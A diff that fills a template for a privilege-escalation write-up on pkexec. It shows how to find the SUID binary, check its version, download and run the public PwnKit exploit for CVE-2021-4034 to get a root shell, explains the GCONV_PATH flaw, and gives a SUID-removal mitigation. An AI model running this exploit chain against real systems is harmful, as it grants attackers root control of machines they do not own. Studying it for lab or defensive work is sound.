@@ -1,34 +1,74 @@
-# SUID PrivEsc: [Binary Name]
+# SUID PrivEsc: pkexec
 
-## 🔍 1. Discovery
+# 1. Discovery
 **Command used to find the SUID bit:**
 ```bash
-find / -perm -4000 -type f 2>/dev/null | grep [binary_name]
+find / -perm -4000 2>/dev/null | grep pkexec
+```
+
 Expected output:
+```text
+/usr/bin/pkexec
+```
+```bash
+# verify pkexec is on the vulnarable version
+/usr/bin/pkexec --version
+```
 
-text
-/usr/bin/[binary_name]
-💥 2. Exploitation
-The exact command to get a root shell:
+expected output:
+```text
+pkexec version 0.105 <-- the version is a dependency for it to work
+```
 
-bash
-[binary_name] [arguments/flags] 
-(Example: find . -exec /bin/sh -p \; -quit)
+# 2. Exploitation
+the exploit command chain:
 
-🧠 3. Why it works (The "Aha!" Moment)
-(Explain the technical flaw here. Why does this command bypass security?)
+we will use a very known CVE called PwnKit (CVE-2021-4034) that will perform the exploit's binary manipulation.
+```bash
+# on your target machine - download the pre-compiled exploit
+wget https://raw.githubusercontent.com/ly4k/PwnKit/main/PwnKit -O PwnKit
 
-Does it spawn a shell?
+# make it executable
+chmod +x PwnKit
 
-Does it allow reading/writing sensitive files (like /etc/shadow or /etc/passwd)?
+# run the exploit
+./PwnKit
+```
 
-Does it allow passing arguments to other binaries?
+command output:
 
-Example: "The -p flag preserves the elevated privileges (EUID) instead of dropping them, which spawns a root shell."
+NO OUTPUT! SHELL SHOULD TURN ROOT:
+```bash
+normalwww-datashell:/$ ./PwnKit      <-- shell change
 
-🛡️ 4. Mitigation (How to fix it)
-*(How would a sysadmin secure this?)_
+rootshell# whoami             <-- shell change
 
-Remove the SUID bit: chmod u-s /usr/bin/[binary_name]
+root
 
-Or, is this a known CVE that needs patching? (Include CVE number if applicable).
+rootshell#
+```
+
+# 3. Command chain breakdown
+Breaking down the command chain:
+
+*   **`wget https://raw.githubusercontent.com/ly4k/PwnKit/main/PwnKit -O PwnKit`** -> download the PwnKit exploit CVE binary
+*   **`chmod +x PwnKit`** -> make the binary executable
+*   **`./PwnKit`** -> execute the privesc exploit binary to get a root shell
+
+3. Why it works
+Breaking down the technical flaw:
+
+The Vulnerability (CVE-2021-4034): pkexec is a SUID root program. If it is called with zero arguments (argc == 0), it fails to validate the environment variables properly.
+
+The Environment Poisoning: The exploit forces pkexec to read environment variables as command-line arguments. It injects a malicious variable called GCONV_PATH.
+
+The Execution: GCONV_PATH tells the system where to find character encoding modules. The exploit points this to a malicious .so (shared object) file.
+
+Root Shell: Because pkexec is running with SUID root privileges, it loads the attacker's malicious .so file as root, instantly executing the code and spawning a root shell.
+
+# 4. Mitigation (How to fix it)
+
+Remove the SUID bit:
+```bash
+chmod u-s /usr/bin/pkexec
+```
